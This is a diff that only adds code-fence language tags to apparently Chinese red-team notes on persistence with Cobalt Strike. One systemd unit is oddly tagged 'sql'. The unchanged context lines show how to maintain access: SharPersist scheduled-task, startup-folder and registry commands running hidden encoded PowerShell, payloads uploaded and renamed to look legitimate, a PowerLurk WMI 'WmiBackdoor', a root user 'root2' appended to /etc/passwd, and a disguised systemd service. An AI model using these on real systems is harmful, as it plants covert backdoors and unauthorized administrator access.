@@ -57,7 +57,7 @@ C:\Tools\SharPersist\SharPersist\bin\Release\SharPersist.exe -t schtask -c
 "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -a "-nop -w hidden
 -enc <base64>" -n "Updater" -m add -o hourly
 
-```
+```text
 
 **参数说明**:
 
@@ -91,7 +91,7 @@ Menu\Programs\Startup`
 
 **使用 SharPersist**:
 
-```
+```text
 beacon> execute-assembly C:\Tools\SharPersist\SharPersist\bin\Release\SharPersist.exe -t startupfolder -c "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -a "-nop -w hidden -enc <base64>" -f "UserEnvSetup" -m add
 ```
 
@@ -110,7 +110,7 @@ beacon> execute-assembly C:\Tools\SharPersist\SharPersist\bin\Release\SharPersis
 
 **使用 SharPersist**:
 
-```
+```text
 beacon> execute-assembly C:\Tools\SharPersist\SharPersist\bin\Release\SharPersist.exe -t reg -c "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -a "-nop -w hidden -enc <base64>" -k "hkcurun" -v "Updater" -m add
 ```
 
@@ -130,7 +130,7 @@ beacon> execute-assembly C:\Tools\SharPersist\SharPersist\bin\Release\SharPersis
 
 ### 4.3 其他注册表持久化位置
 
-```
+```text
 HKCU\Software\Microsoft\Windows\CurrentVersion\RunOnce
 HKLM\Software\Microsoft\Windows\CurrentVersion\Run
 HKLM\Software\Microsoft\Windows\CurrentVersion\RunOnce
@@ -151,7 +151,7 @@ HKLM\Software\Microsoft\Windows NT\CurrentVersion\Winlogon\Shell
 
 **使用 SharPersist**:
 
-```
+```text
 beacon> upload C:\Payloads\tcp-local_x64.svc.exe
 beacon> mv tcp-local_x64.svc.exe legit-svc.exe
 
@@ -211,7 +211,7 @@ beacon> execute-assembly C:\Tools\SharPersist\SharPersist\bin\Release\SharPersis
 
 ### 6.3 使用 PowerLurk 创建
 
-```
+```text
 beacon> upload C:\Payloads\dns-beacon.exe C:\Windows\dns-beacon.exe
 
 beacon> powershell-import C:\Tools\PowerLurk.ps1
@@ -220,7 +220,7 @@ beacon> powershell Register-MaliciousWmiEvent -EventName WmiBackdoor -PermanentC
 
 ### 6.4 清理
 
-```
+```text
 beacon> powershell Unregister-MaliciousWmiEvent -EventName WmiBackdoor
 ```
 
@@ -292,7 +292,7 @@ Cobalt Strike 本身不包含专门的持久化命令。所有持久化通过以
 
 ### 8.3 持久化组合策略
 
-```
+```text
 1. 主要持久化: Windows服务 (SYSTEM级, AUTO_START)
 2. 备用持久化: WMI事件订阅 (用户登录触发)
 3. 备用持久化: COM劫持 + 计划任务 (低频触发)
@@ -337,7 +337,7 @@ echo "root2:Fdzt.eqJQ4s0g:0:0:root:/root:/bin/bash" >> /etc/passwd
 
 类似Windows服务，创建systemd unit文件实现开机自启:
 
-```
+```sql
 [Unit]
 Description=System Update Service
 After=network.target
